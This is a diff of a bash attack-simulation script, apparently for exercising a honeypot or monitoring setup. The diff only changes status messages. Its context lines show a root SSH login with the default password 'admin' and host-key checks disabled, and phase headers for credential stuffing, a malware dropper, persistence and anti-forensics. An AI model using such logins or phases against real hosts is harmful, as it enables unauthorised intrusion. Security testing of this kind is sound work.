@@ -46,7 +46,7 @@ for cred in "${CREDENTIALS[@]}"; do
     sleep 0.3
 done
 
-echo "[✓] Phase 1 completed: Credential stuffing attempts logged."
+echo "[OK] Phase 1 completed: Credential stuffing attempts logged."
 
 # -----------------------------------------------------------------------------
 # PHASE 2: Successful Breach & Post-Exploitation Reconnaissance
@@ -75,7 +75,7 @@ sshpass -p "admin" ssh -o StrictHostKeyChecking=no \
                        -o UserKnownHostsFile=/dev/null \
                        -p $PORT "root@$TARGET" "$RECON_COMMANDS" 2>&1 || true
 
-echo "[✓] Phase 2 completed: Reconnaissance commands executed."
+echo "[OK] Phase 2 completed: Reconnaissance commands executed."
 
 # -----------------------------------------------------------------------------
 # PHASE 3: Malware Staging, Dropper & Execution
@@ -98,7 +98,7 @@ sshpass -p "admin" ssh -o StrictHostKeyChecking=no \
                        -o UserKnownHostsFile=/dev/null \
                        -p $PORT "root@$TARGET" "$MALWARE_COMMANDS" 2>&1 || true
 
-echo "[✓] Phase 3 completed: Malware dropper and execution logged."
+echo "[OK] Phase 3 completed: Malware dropper and execution logged."
 
 # -----------------------------------------------------------------------------
 # PHASE 4: Persistence, Credential Harvesting & Anti-Forensics
@@ -119,7 +119,7 @@ sshpass -p "admin" ssh -o StrictHostKeyChecking=no \
                        -o UserKnownHostsFile=/dev/null \
                        -p $PORT "root@$TARGET" "$PERSISTENCE_COMMANDS" 2>&1 || true
 
-echo "[✓] Phase 4 completed: Persistence and anti-forensics logged."
+echo "[OK] Phase 4 completed: Persistence and anti-forensics logged."
 echo "=========================================================="
-echo "[✓] ALL ATTACK PHASES COMPLETED!"
+echo "[OK] Attack simulation completed."
 echo "=========================================================="
